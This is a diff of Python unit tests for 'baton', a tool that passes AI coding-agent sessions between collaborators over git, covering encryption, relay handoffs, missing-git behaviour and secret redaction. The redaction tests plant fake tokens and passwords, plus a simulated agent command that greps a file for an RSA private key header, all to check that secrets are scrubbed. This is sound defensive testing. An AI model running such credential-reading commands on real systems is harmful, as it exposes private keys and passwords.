+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        push = ("push", "--agent", "codex", "--yes")
+        self.codex_work(cory, "plan the Initech deal", "Initech is drafted")
+        out = self.baton(cory, *push)
+        self.assertIn("Automatic brief", self.sent("cory", "HANDOFF.md"))
+        self.assertNotIn("Initech", self.everyone_sees())
+        self.assertIn('--note "..."', out)              # how to tell someone who can't open the conversation
+        self.codex_work(cory, "plan the Initech deal", "Initech is drafted", "now the Initech price", "Initech: done")
+        self.baton(cory, *push)
+        self.assertNotIn("Initech", self.everyone_sees())
+        out = self.baton(dana, "pull", "--from", "cory")
+        self.assertIn('"plan the Initech deal"', out)
+        self.assertIn("now the Initech price", next((dana.parent / ".claude" / "projects").glob("*/*.jsonl")).read_text(
+            encoding="utf-8"))
+
+    def test_an_automatic_brief_sent_before_encryption_isnt_copied_into_an_encrypted_handoff(self):
+        cory, _dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.codex_work(cory, "plan the Initech deal", "Initech is drafted")
+        self.baton(cory, "push", "--agent", "codex", "--yes", BATON_ENCRYPT="off")
+        self.assertIn("Initech", self.sent("cory", "HANDOFF.md"))       # not encrypted: it says all it can
+        self.assertIn("Initech", self.sent("cory")["session"]["title"])
+        self.baton(cory, "push", "--agent", "codex", "--yes")
+        self.assertIn("Automatic brief", self.sent("cory", "HANDOFF.md"))
+        self.assertNotIn("Initech", self.sent("cory", "HANDOFF.md") + json.dumps(self.sent("cory")))
+
+    def test_an_encrypted_handoff_leaves_earlier_unencrypted_ones_out_of_its_history(self):
+        """They used to stay in the history of the ref it's on, while the receipt said only you could read it."""
+        laptop, desk = self.clone("laptop"), self.clone("desk")
+        for app in (laptop, desk):
+            self.baton(app, "setup", "--name", "sam")
+        self.work(laptop)
+        push = ("push", "--session", self.SID, "--yes")
+        ref = ("--git-dir=" + str(self.remote), "rev-list", "--count", "refs/baton/sam/session")
+        for note in ("one", "two"):
+            self.assertNotIn("earlier copy", self.baton(laptop, *push, "--note", note))     # it says NO already
+        self.assertEqual(self.git(self.d, *ref).strip(), "2")
+        self.assertIn("the secret plan", self.everyone_sees())
+        self.approve_machine(laptop, desk)
+        self.assertIn("earlier copy", self.baton(laptop, *push[:-1], "--preview"))
+        self.assertEqual(self.git(self.d, *ref).strip(), "2")       # a preview changes nothing
+        out = self.baton(laptop, *push, "--note", "three")
+        self.assertIn("only sam can read the conversation", out)
+        self.assertNotIn("the secret plan", self.everyone_sees())
+        self.assertIn("earlier copy", out)                          # and doesn't claim the old ones are gone
+        self.assertNotIn("sent 0 B", out)
+        self.assertEqual(self.git(self.d, *ref).strip(), "1")
+        self.assertIn("earlier copy", self.baton(laptop, *push, "--note", "four"))      # still out there
+        self.assertEqual(self.git(self.d, *ref).strip(), "2")       # encrypted ones are chained as before
+        log = self.baton(laptop, "log")
+        for note in ("one", "two", "three", "four"):                # your own record keeps them all
+            self.assertIn(note, log)
+        self.baton(desk, "pull", "--mine")
+        self.assertTrue(self.has_session(desk))
+
+    def test_a_conversation_that_was_always_encrypted_says_nothing_about_earlier_copies(self):
+        cory, _dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.work(cory)
+        for note in ("one", "two"):
+            self.assertNotIn("earlier copy", self.baton(cory, "push", "--session", self.SID, "--yes", "--note", note))
+
+    def test_a_stale_push_is_still_refused_after_the_history_starts_over(self):
+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.work(cory)
+        push = ("push", "--session", self.SID, "--yes")
+        self.baton(cory, *push, BATON_ENCRYPT="off")
+        self.baton(dana, "pull", "--from", "cory")
+        self.baton(cory, *push, "--note", "now encrypted")
+        self.baton(dana, "pull", "--from", "cory", "--force")
+        self.assertIn("earlier copy", self.baton(dana, *push, "--note", "dana went on"))    # cory's, which she pulled
+        mine = self.session_commit("cory")
+        self.assertIn("dana has continued this session", self.baton(cory, *push, ok=False))
+        self.assertEqual(self.session_commit("cory"), mine)
+
+    def test_an_unencrypted_conversation_is_found_anywhere_in_a_chain(self):
+        store = self.d / "store.git"
+        self.git(self.d, "init", "-q", "--bare", str(store))
+
+        def chain(*handoffs):
+            tip = None
+            for i, name in enumerate(handoffs):
+                tip = baton.write_bundle_commit(store, self.d / "seed", {"meta.json": b"{}", name: b"%d" % i}, "x", tip)
+            return tip
+        sealed = "session.jsonl.pq.age"
+        for name in ("session.jsonl", "session.jsonl.gz", "extra/subagents/a.jsonl", "session-extra.tar.gz"):
+            self.assertTrue(baton.open_in_chain(store, chain(name)), name)
+            self.assertTrue(baton.open_in_chain(store, chain(sealed, name, sealed, sealed)), name)  # made by an older baton
+        self.assertFalse(baton.open_in_chain(store, chain(sealed, "session.jsonl.age", "extras.tar.age", "HANDOFF.md")))
+        self.assertTrue(baton.open_in_chain(store, "0" * 40))       # git can't say: never "it's fine"
+
+    def test_a_cloud_agent_gets_the_longer_automatic_brief_only_when_the_push_starts_it(self):
+        got = []
+
+        class Routine(http.server.BaseHTTPRequestHandler):
+            def do_POST(self):
+                got.append(json.loads(self.rfile.read(int(self.headers["Content-Length"])).decode("utf-8"))["text"])
+                self.send_response(200)
+                self.end_headers()
+                self.wfile.write(b"{}")
+
+            def log_message(self, *a):
+                pass
+        srv = http.server.HTTPServer(("127.0.0.1", 0), Routine)
+        self.addCleanup(srv.server_close)
+        self.addCleanup(srv.shutdown)
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+        here = {"BATON_ALLOW_ANY_FIRE_URL": "1"}
+        cory, dana = self.join("cory", "dana"), self.join("dana", "cory")
+        self.baton(dana, "lend", "cory", "--runs-per-day", "50")
+        self.baton(cory, "cloud", "add", "dana", "--url", "http://127.0.0.1:%d/fire" % srv.server_port, "--token-stdin",
+                   input="tok\n", **here)
+        self.codex_work(cory, "plan the Initech deal", "Initech is drafted")
+        out = self.baton(cory, "push", "--agent", "codex", "--wake", "--yes", **here)
+        self.assertEqual(len(got), 1, out)
+        out = self.baton(cory, "wake", "dana", "--note", "start with the price", **here)
+        self.assertEqual(len(got), 2, out)
+        self.assertEqual(["Initech" in t for t in got], [True, False])
+        self.assertIn("start with the price", got[1])
+        self.assertNotIn("Initech", self.everyone_sees())
+
+    def test_the_preview_shows_the_test_command_everyone_can_read(self):
+        cory, _dana = self.join("cory", "dana"), self.join("dana", "cory")
+        s = cory.parent / ".claude" / "projects" / baton.encode_project(str(cory)) / (self.SID + ".jsonl")
+        s.parent.mkdir(parents=True)
+        s.write_text(baton.try_claude_rows([("user", "test it", None), ("assistant", "ok", ("pytest -q -k initech", "1 passed"))],
+                                           str(cory), self.SID), encoding="utf-8")
+        out = self.baton(cory, "push", "--session", self.SID, "--note", "x", "--preview")
+        line = next((x for x in out.splitlines() if "pytest -q -k initech" in x), "")
+        self.assertIn("readable by anyone who can read the repo", line)
+
+    def relay_to_dana(self):
+        """cory's relay is at dana's step, eve is next, and dana (whose partner is cory) has picked it up."""
+        cory, dana, eve = self.join("cory", "dana"), self.join("dana", "cory"), self.join("eve", "cory")
+        self.baton(cory, "push", "--no-session", "--yes", "--note", "go", "--relay", "human:dana:write it",
+                   "--relay", "human:eve:review it")
+        self.baton(dana, "pull", "--from", "cory")
+        return cory, dana, eve
+
+    def test_to_someone_else_doesnt_take_your_relay_step(self):
+        _cory, dana, _eve = self.relay_to_dana()
+        plain = ("push", "--no-session", "--yes", "--note")
+        out = self.baton(dana, *plain, "a question", "--to", "cory")
+        self.assertEqual((self.sent("dana")["to"], self.sent("dana")["relay"]), ("cory", None))
+        self.assertIn("relay step", out)                # still yours to do, and it says so
+        for who in ("cory", "eve"):
+            self.baton(dana, "ask", who, "are you there?")
+            self.assertEqual((self.sent("dana-ask")["to"], self.sent("dana-ask")["relay"]), (who, None))
+        out = self.baton(dana, *plain, "written")
+        self.assertEqual(self.sent("dana")["to"], "eve")
+        self.assertEqual([s["status"] for s in self.sent("dana")["relay"]], ["done", "active"])
+        self.assertIn("goes to eve", out)               # not to your partner, and it says why
+        self.baton(dana, *plain, "another thing")
+        self.assertEqual((self.sent("dana")["to"], self.sent("dana")["relay"]), ("cory", None))
+
+    def test_naming_the_next_person_completes_your_relay_step(self):
+        _cory, dana, _eve = self.relay_to_dana()
+        self.baton(dana, "push", "--no-session", "--yes", "--note", "written", "--to", "eve")
+        self.assertEqual([s["status"] for s in self.sent("dana")["relay"]], ["done", "active"])
+
+    def test_a_relay_step_is_used_up_only_by_a_handoff_that_went_out(self):
+        _cory, dana, _eve = self.relay_to_dana()
+        push = ("push", "--no-session", "--note", "written")
+        self.assertIn("send to eve", self.baton(dana, *push, "--preview"))
+        self.baton(dana, "snapshot", "--no-session", "--note", "a copy")
+        hook = self.remote / "hooks" / "pre-receive"
+        hook.write_text("#!/bin/sh\nexit 1\n")
+        hook.chmod(0o755)
+        self.baton(dana, *push, "--yes", ok=False)      # the remote refuses it
+        hook.unlink()
+        self.baton(dana, *push, "--yes")
+        self.assertEqual(self.sent("dana")["to"], "eve")
+
+    def test_finishing_one_relay_step_keeps_another_picked_up_meanwhile(self):
+        _cory, dana, eve = self.relay_to_dana()
+        self.baton(eve, "push", "--no-session", "--yes", "--note", "go", "--relay", "human:dana:check the docs",
+                   "--relay", "human:cory:ship them")
+        # dana's push waits at "Send it?" while another terminal picks up eve's relay
+        code = ("import builtins, subprocess, sys\nsys.path.insert(0, %r)\nimport baton_cli as b\n"
+                "def answer(q):\n"
+                "    subprocess.run([sys.executable, %r, 'pull', '--from', 'eve'], check=True, stdin=subprocess.DEVNULL)\n"
+                "    return 'y'\n"
+                "b.tty, builtins.input = lambda: True, answer\nsys.exit(b.main(sys.argv[1:]))\n"
+                % (str(HERE.parent), str(HERE.parent / "baton")))
+        p = subprocess.run([sys.executable, "-c", code, "push", "--no-session", "--note", "written"], cwd=str(dana),
+                           env=dict(baton.try_env(dana.parent, encrypt=True), PATH=self.path), stdin=subprocess.DEVNULL,
+                           capture_output=True, text=True, encoding="utf-8", timeout=120)
+        self.assertEqual(p.returncode, 0, p.stdout + p.stderr)
+        self.assertEqual((self.sent("dana")["to"], self.sent("dana")["relay"][0]["task"]), ("eve", "write it"))
+        self.baton(dana, "push", "--no-session", "--yes", "--note", "checked")
+        self.assertEqual([(s["task"], s["status"]) for s in self.sent("dana")["relay"] or []],
+                         [("check the docs", "done"), ("ship them", "active")])
+        self.baton(dana, "push", "--no-session", "--yes", "--note", "another thing")
+        self.assertIsNone(self.sent("dana")["relay"])
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_a_watcher_passes_an_agents_relay_step_on(self):
+        cory, dana, _eve = self.join("cory", "dana"), self.join("dana", "cory"), self.join("eve", "cory")
+        self.fake_claude()
+        self.baton(cory, "push", "--no-session", "--yes", "--note", "go", "--relay", "agent:dana:write it",
+                   "--relay", "human:eve:review it")
+        self.assertIn("handed back as dana-night", self.baton(dana, "watch", "--once", "--repo", str(dana)))
+        self.assertEqual((self.sent("dana-night")["to"], [s["status"] for s in self.sent("dana-night")["relay"]]),
+                         ("eve", ["done", "active"]))
+
+    def sent_text(self, who):
+        """Everything readable in who's latest handoff: the brief, the metadata and the commit message."""
+        ref = "refs/baton/%s/session" % who
+        remote = "--git-dir=" + str(self.remote)
+        return {"HANDOFF.md": self.git(self.d, remote, "cat-file", "blob", ref + ":HANDOFF.md"),
+                "meta.json": self.git(self.d, remote, "cat-file", "blob", ref + ":meta.json"),
+                "message": self.git(self.d, remote, "log", "-1", "--format=%B", ref)}
+
+    def test_a_key_in_anything_you_type_for_a_handoff_is_redacted(self):
+        cory, key = self.clone("cory"), baton.TRY_SECRET
+        self.baton(cory, "init", "--name", "cory", "--partner", "dana")
+        self.work(cory)
+        (cory / "wip.txt").write_text("key = %s\n" % key)
+        brief = cory.parent / "brief.md"
+        brief.write_text("## Objective\nship it with %s\n" % key)
+        self.baton(cory, "push", "--session", self.SID, "--yes", "--brief", str(brief), "--note", "the note " + key,
+                   "--reason", "because " + key, "--relay", "agent:dana:run the tests with " + key,
+                   "--relay", "human:cory:review with " + key)
+        sent = self.sent_text("cory")
+        for name, text in sent.items():
+            with self.subTest(name):
+                self.assertNotIn(key, text)
+                self.assertIn(baton.REDACTED, text)
+        for words in ("ship it with", "the note", "run the tests with"):
+            self.assertIn(words + " " + baton.REDACTED, sent["HANDOFF.md"])
+        self.assertEqual([s["task"] for s in json.loads(sent["meta.json"])["relay"]],
+                         ["run the tests with " + baton.REDACTED, "review with " + baton.REDACTED])
+        # Code is different: it arrives exactly as it was, so the docs never promise it's redacted
+        self.assertIn(key, self.git(self.d, "--git-dir=" + str(self.remote), "cat-file", "blob", "refs/heads/baton/cory:wip.txt"))
+
+    def without_git(self):
+        """From here on nothing is on this sandbox's PATH, as on a computer without git."""
+        empty = self.d / "empty"
+        empty.mkdir()
+        self.path = str(empty)
+
+    def test_without_git_every_command_that_needs_it_says_so_in_one_line(self):
+        cory = self.clone("cory")
+        self.baton(cory, "init", "--name", "cory", "--partner", "dana")
+        self.work(cory)
+        self.without_git()
+        wrong = []
+        for cmd in (["try", "--fast"], ["setup"], ["setup", "--name", "cory"], ["push", "--session", self.SID, "--yes"],
+                    ["pull"], ["pull", str(self.remote)], ["list"], ["inbox"], ["team"], ["log"],
+                    ["why", "a.txt:1"], ["view", "--no-open"], ["export"], ["verify"], ["undo"], ["lend", "dana"],
+                    ["relay"], ["wake"], ["ask", "dana", "hi"], ["follow", "--once"], ["invite"], ["cloud", "announce"],
+                    ["init", "--private"], ["repo", "create", "--dry-run"], ["gate", "--owner", "dana"]):
+            out = self.baton(cory, *cmd, ok=None).strip()
+            if not (out.startswith("baton: git isn't installed") and len(out.splitlines()) == 1):
+                wrong.append((" ".join(cmd), out[-300:]))
+        self.assertFalse(wrong, "\n".join("%s: %s" % w for w in wrong))
+        self.assertFalse((cory.parent / ".claude" / "settings.json").exists(), "setup went halfway")
+        for cmd in (["doctor"],) + (() if os.name == "nt" else (["watch", "--once", "--dry-run"],)):    # these say more first
+            out = self.baton(cory, *cmd, ok=False)
+            self.assertNotIn("Traceback", out)
+            self.assertTrue(out.strip().splitlines()[-1].startswith("baton: git isn't installed"), out)
+        new = self.d / "new"                                        # no clone of the repo yet: a link would make one
+        new.mkdir()
+        out = self.baton(new, "pull", str(self.remote), home=new, ok=False)
+        self.assertTrue(out.startswith("baton: git isn't installed") and len(out.strip().splitlines()) == 1, out)
+        self.assertFalse((new / "code").exists())
+        for cmd in ("guide", "status"):
+            self.baton(cory, cmd)                                  # what works without git still does
+
+    def stock_mac(self, app, tools_installed=False):
+        """Mocks a Mac whose git is Apple's /usr/bin/git, which without the command line tools only opens an install
+        dialog. Returns the list of programs that get started."""
+        ran, home = [], app.parent
+
+        def run(cmd, *a, **k):
+            ran.append(os.path.basename(cmd[0]))
+            ok = tools_installed and ran[-1] == "xcode-select"
+            err = "" if ok else "xcode-select: note: No developer tools were found, requesting install."
+            text = k.get("text")
+            return subprocess.CompletedProcess(cmd, 0 if ok else 1, "" if text else b"", err if text else err.encode())
+        for p in (mock.patch.dict(os.environ, baton.try_env(home), clear=True), mock.patch.object(sys, "platform", "darwin"),
+                  mock.patch.object(baton, "HOME", home), mock.patch.object(baton, "BATON_HOME", home / ".baton"),
+                  mock.patch.object(baton, "CLAUDE_HOME", home / ".claude"),
+                  mock.patch.object(shutil, "which", lambda name, **k: "/usr/bin/git" if name == "git" else None),
+                  mock.patch.object(subprocess, "run", run), mock.patch.object(baton, "_GIT_STUB", [])):
+            p.start()
+            self.addCleanup(p.stop)
+        self.addCleanup(os.chdir, os.getcwd())
+        os.chdir(str(app))
+        return ran
+
+    @unittest.skipIf(os.name == "nt", "about /usr/bin/git on a Mac")
+    def test_a_mac_without_the_command_line_tools_gets_the_same_line(self):
+        cory = self.clone("cory")
+        self.baton(cory, "init", "--name", "cory", "--partner", "dana")
+        self.work(cory)
+        ran = self.stock_mac(cory)
+        for cmd in (["try", "--fast"], ["setup"], ["push", "--session", self.SID, "--yes"], ["pull"], ["list"], ["team"],
+                    ["pull", str(self.remote)], ["why", "a.txt:1"], ["init", "--private"], ["export"]):
+            with self.subTest(cmd), mock.patch.object(sys, "stdout", io.StringIO()) as out, \
+                    mock.patch.object(sys, "stderr", io.StringIO()) as err:
+                self.assertEqual(baton.main(cmd), 1)
+                self.assertEqual((out.getvalue(), err.getvalue()), ("", "baton: %s\n" % baton.NO_GIT))
+        self.assertEqual(ran, ["xcode-select"])     # asked once, and Apple's git, which opens a dialog, never started
+        self.assertTrue(list((cory.parent / ".baton" / "backups").glob("*/*/session.jsonl.gz")), "no local backup")
+
+    @unittest.skipIf(os.name == "nt", "about /usr/bin/git on a Mac")
+    def test_hooks_on_a_mac_never_ask_about_git(self):
+        cory = self.clone("cory")
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.work(cory)
+        ran = self.stock_mac(cory)
+        event = json.dumps({"session_id": self.SID, "cwd": str(cory), "context_window": {"used_percentage": 96}})
+        for cmd in (["statusline"], ["hook", "session-start"], ["hook", "prompt"], ["push", "--hook", "--reason", "pre-compact"]):
+            with self.subTest(cmd), mock.patch.object(baton, "spawn_detached"), \
+                    mock.patch.object(sys, "stdin", io.StringIO(event)), mock.patch.object(sys, "stdout", io.StringIO()), \
+                    mock.patch.object(sys, "stderr", io.StringIO()) as err:
+                self.assertEqual((baton.main(cmd), err.getvalue()), (0, ""))
+        self.assertEqual(ran, [])
+
+    @unittest.skipIf(os.name == "nt", "about /usr/bin/git on a Mac")
+    def test_a_mac_with_the_command_line_tools_has_git(self):
+        ran = self.stock_mac(self.clone("cory"), tools_installed=True)
+        self.assertTrue(baton.has_git() and baton.has_git())
+        self.assertEqual(ran, ["xcode-select"])
+        with mock.patch.object(shutil, "which", lambda name, **k: "/opt/homebrew/bin/git"), \
+                mock.patch.object(baton, "_GIT_STUB", []):
+            self.assertTrue(baton.has_git())
+        self.assertEqual(ran, ["xcode-select"])     # another git isn't Apple's: nothing to ask
+
+    def test_without_git_claude_code_never_notices(self):
+        cory = self.clone("cory")
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.work(cory)
+        self.without_git()
+        started = self.run_automatic(cory, self.SID, ok=None)       # every hook and the statusline exit 0 and say nothing
+        self.assertTrue(started["PreCompact"] and started["statusline"])
+        shutil.rmtree(str(cory.parent / ".baton" / "state"))        # not "ran <2 min ago"
+        out = self.baton(cory, *started["PreCompact"][0], ok=False)     # in the background, so this only reaches the log
+        self.assertIn("git isn't installed", out)
+        self.assertNotIn("Traceback", out)
+        self.assertTrue(list((cory.parent / ".baton" / "backups").glob("*/*/session.jsonl.gz")), "no local backup")
+
+    KEY = "gh" + "p_R8kL2mN9qX4vB7cZ1wE5tY3uI6oP0aS2dF4g"
+
+    def key_at(self, cut, start=""):
+        """Text whose key starts 12 characters before `cut`: shortened first, the rest no longer looks like a key."""
+        return start + "x " * ((cut - 12 - len(start)) // 2) + self.KEY
+
+    def test_the_start_of_a_key_doesnt_survive_where_text_is_shortened(self):
+        self.baton(self.clone("dana"), "setup", "--name", "dana", "--partner", "claude", "--continue", "off")
+        for n, agent in enumerate(("claude", "codex", "gemini")):
+            with self.subTest(agent):
+                app, sid = self.clone(agent), "66666666-0000-0000-0000-00000000060%d" % n
+                self.baton(app, "init", "--name", agent, "--partner", "dana")
+                if agent == "claude":
+                    self.work(app, sid)
+                    s = next((app.parent / ".claude" / "projects").glob("*/*.jsonl"))
+                    rows = [{"type": "user", "cwd": str(app), "sessionId": sid,
+                             "message": {"role": "user", "content": self.key_at(600)}},
+                            {"type": "assistant", "message": {"role": "assistant", "content": [
+                                {"type": "tool_use", "id": "t1", "name": "Bash",
+                                 "input": {"command": self.key_at(120, "pytest ")}}]}},
+                            {"type": "last-prompt", "lastPrompt": self.key_at(200)}]
+                    s.write_text("".join(json.dumps(r) + "\n" for r in rows), encoding="utf-8")
+                else:
+                    turns = [{"role": r, "text": t, "tools": [], "ts": None} for r, t in (
+                        ("user", self.key_at(80)), ("assistant", self.key_at(1200)), ("user", self.key_at(200)))]
+                    if agent == "codex":
+                        s = app.parent / ".codex" / "sessions" / "2026" / "01" / "01" / ("rollout-2026-01-01T00-00-00-%s.jsonl" % sid)
+                        text = baton.codex_session_text(turns, sid, str(app))
+                    else:
+                        s = app.parent / ".gemini" / "tmp" / "app" / "chats" / ("session-2026-01-01T00-00-%s.jsonl" % sid[:8])
+                        text = baton.gemini_session_text(turns, sid, app)
+                    s.parent.mkdir(parents=True)
+                    s.write_text(text, encoding="utf-8")
+                    if agent == "gemini":
+                        (s.parent.parent / ".project_root").write_text(str(app), encoding="utf-8")
+                # unencrypted: otherwise the last prompt isn't in what others can read, and a leak couldn't be seen here
+                self.baton(app, "push", "--agent", agent, "--session", sid, "--yes", "--auto-brief", BATON_ENCRYPT="off")
+                sent, meta = self.sent_text(agent), self.sent_meta(agent)
+                self.assertEqual([name for name, text in sent.items() if self.KEY[:4] in text], [])
+                self.assertIn("Automatic brief", sent["HANDOFF.md"])
+                self.assertIn("x x", meta["session"]["last_prompt"])
+                self.assertIn("x x", meta["checks"]["test"]["cmd"] if agent == "claude" else meta["session"]["title"])
+
+    @unittest.skipIf(os.name == "nt", "baton watch needs macOS or Linux")
+    def test_the_live_view_redacts_before_it_shortens_and_knows_your_own_patterns(self):
+        cory, dana = self.clone("cory"), self.clone("dana")
+        for app, partner in ((cory, "dana"), (dana, "cory")):
+            self.baton(app, "setup", "--name", app.parent.name, "--partner", partner, "--continue", "off")
+        f = dana.parent / ".baton" / "config.json"
+        f.write_text(json.dumps(dict(json.loads(f.read_text(encoding="utf-8")), redact_patterns=["ACME-[a-z]+-[0-9]+"])),
+                     encoding="utf-8")
+        events = [{"type": "assistant", "message": {"content": [
+                       {"type": "text", "text": "deploying with ACME-badge-4711"},
+                       {"type": "text", "text": self.key_at(600)},
+                       {"type": "tool_use", "name": "Bash", "input": {"command": self.key_at(160)}}]}},
+                  {"type": "result", "result": self.key_at(600)}]
+        claude = self.bin / "claude"
+        claude.write_text("#!%s\nprint(%r)\n" % (sys.executable, "\n".join(json.dumps(e) for e in events)), encoding="utf-8")
+        claude.chmod(0o755)
+        self.work(cory)
+        self.baton(cory, "push", "--session", self.SID, "--wake", "--yes", "--note", "keep going")
+        self.baton(dana, "watch", "--once", "--repo", str(dana))
+        live = json.loads(self.git(self.d, "--git-dir=" + str(self.remote), "cat-file", "blob",
+                                   "refs/baton/dana-night/live:live.json"))
+        shown = "\n".join(live["lines"])
+        self.assertIn("deploying with " + baton.REDACTED, shown)
+        for start in ("claude: x x", "Bash x x", "result: x x"):
+            self.assertIn(start, shown)
+        self.assertNotIn(self.KEY[:4], shown)
+
+    def test_a_key_cut_off_by_the_cloud_agents_limit_isnt_sent(self):
+        text = baton.wake_text(dict(baton.DEFAULTS), {"from": "cory"}, self.key_at(6000), self.d, "wake")
+        self.assertIn("x x", text)
+        self.assertNotIn(self.KEY[:4], text)
+
+    def test_a_conversation_with_quoted_passwords_arrives_whole_without_them(self):
+        cory, dana, pw = self.clone("cory"), self.clone("dana"), "hunter22xyz"
+        for app, partner in ((cory, "dana"), (dana, "cory")):
+            self.baton(app, "setup", "--name", app.parent.name, "--partner", partner, "--continue", "off")
+        self.work(cory)
+        said = [{"role": "user", "content": 'use DB_PASSWORD="%s" and API_KEY: "%s"' % (pw, pw)},
+                {"role": "assistant", "content": [{"type": "tool_use", "id": "t1", "name": "Bash", "input": {
+                    "command": 'login --password "%s" && grep "-----BEGIN RSA PRIV%s" key.txt' % (pw, "ATE KEY-----")}}],
+                 "usage": {"output_tokens": 12345678}},
+                {"role": "user", "content": [{"type": "tool_result", "tool_use_id": "t1", "content":
+                    json.dumps({"password": pw, "log": json.dumps({"db_password": pw})}) + "\nXq7Lm2Pz9Rt4Vk8Wn3Bc6Hd1Jf5Gs0Ny7Q"}]},
+                {"role": "assistant", "content": [{"type": "text", "text": 'done: password = input("Password: ")'}]}]
+        mine = next((cory.parent / ".claude" / "projects").glob("*/*.jsonl"))
+        with open(str(mine), "a", encoding="utf-8") as f:
+            for i, m in enumerate(said):
+                row = {"type": m["role"], "uuid": "u%d" % i, "cwd": str(cory), "sessionId": self.SID, "message": m}
+                f.write(json.dumps(row, separators=(",", ":")) + "\n")
+        self.baton(cory, "push", "--session", self.SID, "--yes", "--note", "over to you")
+        self.baton(dana, "pull", "--from", "cory")
+        theirs = next((dana.parent / ".claude" / "projects").glob("*/%s.jsonl" % self.SID)).read_text(encoding="utf-8")
+        self.assertNotIn(pw, theirs)
+        got = [json.loads(line)["message"] for line in theirs.splitlines() if '"uuid":"u' in line]
+        want = json.dumps(said).replace(pw, baton.REDACTED).replace("Xq7Lm2Pz9Rt4Vk8Wn3Bc6Hd1Jf5Gs0Ny7Q", baton.REDACTED)
+        self.assertEqual(got, json.loads(want.replace("-----BEGIN RSA PRIV" + "ATE KEY-----", baton.REDACTED)))
+        # and dana can hand the same conversation back
+        self.baton(dana, "push", "--session", self.SID, "--yes", "--note", "back to you")
+        self.baton(cory, "pull", "--from", "dana")
+        self.assertNotIn(pw, mine.read_text(encoding="utf-8"))
+        self.assertEqual(len([json.loads(line) for line in mine.read_text(encoding="utf-8").splitlines()]), 5)
+
+    def test_your_policy_text_is_never_published(self):
+        cory, key = self.clone("cory"), baton.TRY_SECRET
+        self.baton(cory, "setup", "--name", "cory", "--partner", "dana", "--continue", "off")
+        self.baton(cory, "policy", "--add-stop", "using " + key)
+        self.baton(cory, "cloud", "announce", "--for", "dana")
+        self.baton(cory, "lend", "dana", "--runs-per-day", "2")
+        self.assertEqual(self.policy("cory")["lend"]["dana"]["runs_per_day"], 2)      # the rules did get there
+        self.assertNotIn(key, json.dumps(self.policy("cory")))
+
+    def test_a_key_already_in_a_relay_isnt_sent_again(self):
+        """baton 0.12.1 and older sent relay steps as typed; "redact": false still does."""
+        cory, dana, key = self.clone("cory"), self.clone("dana"), baton.TRY_SECRET
+
+        def redaction(on):
+            f = cory.parent / ".baton" / "config.json"
+            f.write_text(json.dumps(dict(json.loads(f.read_text(encoding="utf-8")), redact=on)), encoding="utf-8")
+        for app, partner in ((cory, "dana"), (dana, "cory")):
+            self.baton(app, "init", "--name", app.parent.name, "--partner", partner)
+        self.work(cory)
+        redaction(False)
+        self.baton(cory, "push", "--session", self.SID, "--yes", "--relay", "human:dana:test with " + key,
+                   "--relay", "human:cory:review with " + key)
+        before = self.sent_text("cory")
+        self.assertIn(key, before["HANDOFF.md"])
+        self.assertIn(key, before["meta.json"])
+        self.baton(dana, "pull", "--from", "cory")
+        redaction(True)
+        self.baton(cory, "push", "--session", self.SID, "--yes")        # nothing new written: the last brief goes along
+        self.assertIn("carried over from an earlier handoff", self.sent_text("cory")["HANDOFF.md"])
+        self.baton(dana, "push", "--session", self.SID, "--yes", "--force", "--note", "tested")
+        self.assertEqual([s["status"] for s in self.sent_meta("dana")["relay"]], ["done", "active"])
+        for who in ("cory", "dana"):
+            for name, text in self.sent_text(who).items():
+                with self.subTest(who=who, file=name):
+                    self.assertNotIn(key, text)
+
+
 class Try(unittest.TestCase):
     """`baton try`: the whole loop in a sandbox that never points at the user's own baton, git or AI setup."""
 
@@ -1439,6 +4037,7 @@ class Try(unittest.TestCase):
             home.mkdir()
             tmp.mkdir()
             env = dict(os.environ, HOME=str(home), BATON_HOME=str(home / ".baton"), TMPDIR=str(tmp))
+            env.pop("UV", None)      # under `uv run`, the install line would say uv instead of pipx
             if path:
                 env["PATH"] = path
             if user:
@@ -1505,7 +4104,7 @@ class Try(unittest.TestCase):
             shutil.rmtree(bindir)
         headings = [line for line in out.splitlines() if line[:1].isdigit() and line[1:4] == "/5 "]
         self.assertEqual(len(headings), 5, out)
-        for line in headings + [line for line in out.splitlines() if line.startswith(("  1. ", "  2. ", "  3. "))]:
+        for line in headings + [line for line in out.splitlines() if line.startswith(("  0. ", "  1. ", "  2. ", "  3. "))]:
             self.assertIn(line, recorded, "baton try's output changed; re-record docs/demo (see this test's docstring)")
 
 
